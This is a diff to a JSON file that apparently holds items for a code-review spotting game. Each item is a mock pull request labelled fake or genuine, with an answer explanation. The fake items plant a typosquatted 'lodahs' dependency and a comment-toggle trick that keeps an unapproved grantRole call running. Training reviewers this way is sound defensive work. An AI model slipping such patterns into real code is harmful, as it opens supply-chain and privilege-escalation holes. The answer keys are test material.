+      "description": "Bumps vite. Release notes: bug fixes only.",
+      "fake": false,
+      "files": [
+        {
+          "path": "package.json",
+          "lines": [
+            {
+              "kind": " ",
+              "text": "  \"devDependencies\": {"
+            },
+            {
+              "kind": " ",
+              "text": "    \"typescript\": \"~5.8.0\","
+            },
+            {
+              "kind": "-",
+              "text": "    \"vite\": \"^7.1.4\""
+            },
+            {
+              "kind": "+",
+              "text": "    \"vite\": \"^7.1.5\"",
+              "tell": false
+            },
+            {
+              "kind": " ",
+              "text": "  }"
+            }
+          ]
+        }
+      ],
+      "explanation": "One version bump of a well-known package, no scripts added, no new dependencies."
+    },
+    {
+      "id": "typosquat",
+      "title": "Add lodash for deep clone helper",
+      "author": "helper-hank",
+      "branch": "feat/deep-clone",
+      "description": "Replaces our hand-rolled clone with lodash. Less code, fewer bugs.",
+      "fake": true,
+      "files": [
+        {
+          "path": "package.json",
+          "lines": [
+            {
+              "kind": " ",
+              "text": "  \"dependencies\": {"
+            },
+            {
+              "kind": " ",
+              "text": "    \"express\": \"^4.21.0\","
+            },
+            {
+              "kind": "+",
+              "text": "    \"lodahs\": \"^4.17.21\",",
+              "tell": true
+            },
+            {
+              "kind": " ",
+              "text": "    \"zod\": \"^3.23.8\""
+            },
+            {
+              "kind": " ",
+              "text": "  }"
+            }
+          ]
+        },
+        {
+          "path": "src/util/clone.js",
+          "lines": [
+            {
+              "kind": "-",
+              "text": "export function deepClone(o) { return JSON.parse(JSON.stringify(o)); }"
+            },
+            {
+              "kind": "+",
+              "text": "import cloneDeep from 'lodahs/cloneDeep';",
+              "tell": false
+            },
+            {
+              "kind": "+",
+              "text": "export const deepClone = cloneDeep;",
+              "tell": false
+            }
+          ]
+        }
+      ],
+      "explanation": "`lodahs` ≠ `lodash`. A typosquatted package (often with a postinstall script) was added and imported."
+    },
+    {
+      "id": "toggle-comment",
+      "title": "Roll out approval flow (behind toggle)",
+      "author": "refactor-rick",
+      "branch": "feat/approval-flow",
+      "description": "New approval step for role requests. Old path is disabled for now, flip it later.",
+      "fake": true,
+      "files": [
+        {
+          "path": "src/admin/roles.js",
+          "lines": [
+            {
+              "kind": " ",
+              "text": "export function requestRole(req) {"
+            },
+            {
+              "kind": "-",
+              "text": "  grantRole(req.user, req.body.role);"
+            },
+            {
+              "kind": "+",
+              "text": "  //* legacy path, disabled during rollout",
+              "tell": true
+            },
+            {
+              "kind": "+",
+              "text": "  grantRole(req.user, req.body.role);",
+              "tell": false
+            },
+            {
+              "kind": "+",
+              "text": "  /*/",
+              "tell": false
+            },
+            {
+              "kind": "+",
+              "text": "  requireApproval(req.user, req.body.role);",
+              "tell": false
+            },
+            {
+              "kind": "+",
+              "text": "  //*/",
+              "tell": false
+            },
+            {
+              "kind": " ",
+              "text": "}"
+            }
+          ]
+        }
+      ],
+      "explanation": "`//*` is a line comment, not a block-comment opener, so `grantRole` still runs. The `/*/ ... //*/` block hides `requireApproval` instead. The classic comment toggle trick, reversed."
+    }
+  ]
+}
